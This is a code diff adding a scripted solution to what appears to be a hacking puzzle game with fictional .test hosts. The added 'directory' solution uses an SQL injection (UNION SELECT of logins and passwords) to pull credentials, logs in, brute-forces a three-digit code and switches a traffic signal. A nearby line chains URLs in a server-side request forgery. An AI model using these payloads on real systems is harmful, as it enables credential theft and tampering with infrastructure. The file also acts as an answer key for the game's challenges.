@@ -83,6 +83,13 @@ export const solutions: Record<string, (game: Game) => void> = {
       'curl "http://board.kremen.test/preview?url=http://timetable.kremen.test/go?to=http://ctrl.lan/set?node=J07%2526phase=EW"',
     );
   },
+  directory: (g) => {
+    const out = run(g, `curl "http://book.kremen.test/search?name=x' UNION SELECT login, pass FROM accounts --"`);
+    g.vars.P = JSON.parse(out.split('\n\n')[1]).find((r: { name: string }) => r.name === 'g.stone').room;
+    run(g, 'curl -d "user=g.stone&pass=$P" http://desk.kremen.test/login');
+    run(g, 'fuzz 000..999 curl -d "code=FUZZ" http://desk.kremen.test/code');
+    run(g, 'curl -d "signal=J01&phase=NS" http://desk.kremen.test/phase');
+  },
 };
 
 /** What to do on the road when lights are not all there is. Found by trying, kept because it works from most moments. */
